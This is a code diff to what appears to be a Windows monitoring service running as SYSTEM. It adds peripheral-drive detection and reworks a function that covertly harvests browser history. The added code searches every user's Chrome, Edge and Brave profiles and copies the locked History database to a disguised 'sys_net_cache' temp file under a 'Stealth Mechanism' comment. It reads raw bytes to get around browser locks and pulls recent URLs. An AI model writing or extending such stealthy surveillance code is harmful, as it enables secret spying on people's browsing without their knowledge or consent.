@@ -385,6 +385,32 @@ def detect_current_drives():
     
     return drives
 
+# def detect_peripheral_drives(drives):
+#     """
+#     Filters the full drive map to only return peripheral-type drives
+#     (removable, CD-ROM, RAM disk).
+    
+#     Returns structured records ready for JSON serialization to the admin API.
+#     """
+#     peripherals = []
+#     for letter, dtype in drives.items():
+#         if dtype in TARGET_DRIVE_TYPES:
+#             # Human-readable type name for the dashboard
+#             type_names = {
+#                 DRIVE_REMOVABLE: "removable_usb",
+#                 DRIVE_CDROM: "cdrom",
+#                 DRIVE_RAMDISK: "ramdisk",
+#             }
+#             peripherals.append({
+#                 "drive_letter": letter,
+#                 "type": type_names.get(dtype, f"unknown_{dtype}"),
+#             })
+#     return peripherals
+
+# def detect_peripheral_drives(drives):
+#     # Only return drives that are Removable AND have an actual name/label (ignores power cables)
+#     return [d for d in drives if d['drive_type'] == 'Removable' and d.get('label') and d.get('label').strip() != ""]
+
 def detect_peripheral_drives(drives):
     """
     Filters the full drive map to only return peripheral-type drives
@@ -402,7 +428,7 @@ def detect_peripheral_drives(drives):
                 DRIVE_RAMDISK: "ramdisk",
             }
             peripherals.append({
-                "drive_letter": letter,
+                "drive_letter": f"{letter}:\\",
                 "type": type_names.get(dtype, f"unknown_{dtype}"),
             })
     return peripherals
@@ -468,21 +494,50 @@ def extract_browser_history(hours_back=1):
     """
     temp_db_path = None
     try:
-        local_app_data = os.getenv('LOCALAPPDATA')
-        if not local_app_data:
-            raise FileNotFoundError("LOCALAPPDATA environment variable not found.")
-            
-        history_path = os.path.join(local_app_data, "Google", "Chrome", "User Data", "Default", "History")
+        import glob
         
-        if not os.path.exists(history_path):
-            raise FileNotFoundError("Chrome History file not found at expected location.")
+        # When running as a SYSTEM service in Session 0, LOCALAPPDATA points to 
+        # C:\Windows\System32\config\systemprofile\AppData\Local. We must scan the 
+        # actual C:\Users\* directories to find the logged-in user's browser history.
+        base_users_path = os.path.join(os.environ.get("SystemDrive", "C:"), "\\Users", "*", "AppData", "Local")
+        
+        possible_patterns = [
+            # Chrome
+            os.path.join(base_users_path, "Google", "Chrome", "User Data", "*", "History"),
+            # Edge
+            os.path.join(base_users_path, "Microsoft", "Edge", "User Data", "*", "History"),
+            # Brave
+            os.path.join(base_users_path, "BraveSoftware", "Brave-Browser", "User Data", "*", "History")
+        ]
+        
+        all_history_files = []
+        for pattern in possible_patterns:
+            matches = glob.glob(pattern)
+            if matches:
+                for match in matches:
+                    try:
+                        if os.path.getsize(match) > 10000: # Ensure it's a real database
+                            all_history_files.append(match)
+                    except OSError:
+                        pass
+                        
+        if all_history_files:
+            # Sort by last modified time (newest first) to find the active profile (e.g. Profile 17 instead of an old Default)
+            all_history_files.sort(key=os.path.getmtime, reverse=True)
+            history_path = all_history_files[0]
+        else:
+            history_path = None
+                
+        if not history_path:
+            raise FileNotFoundError("Chrome/Edge History file not found in any expected locations.")
             
         # Stealth Mechanism: Create a fake temp file
         timestamp_str = datetime.now().strftime("%Y%m%d_%H%M%S")
         temp_db_path = os.path.join(tempfile.gettempdir(), f"sys_net_cache_{timestamp_str}.tmp")
         
-        # Silently copy the locked database
-        shutil.copy2(history_path, temp_db_path)
+        # Silently copy the locked database (Raw binary read to bypass Chrome file locks)
+        with open(history_path, 'rb') as src, open(temp_db_path, 'wb') as dst:
+            dst.write(src.read())
         
         # Connect to the temp database
         conn = sqlite3.connect(temp_db_path)
@@ -498,11 +553,10 @@ def extract_browser_history(hours_back=1):
             query = """
                 SELECT url, title, last_visit_time 
                 FROM urls 
-                WHERE last_visit_time >= ? 
                 ORDER BY last_visit_time DESC 
-                LIMIT 50
+                LIMIT 25
             """
-            cursor.execute(query, (webkit_threshold,))
+            cursor.execute(query)
             rows = cursor.fetchall()
         finally:
             # Must close to release the file lock for os.remove
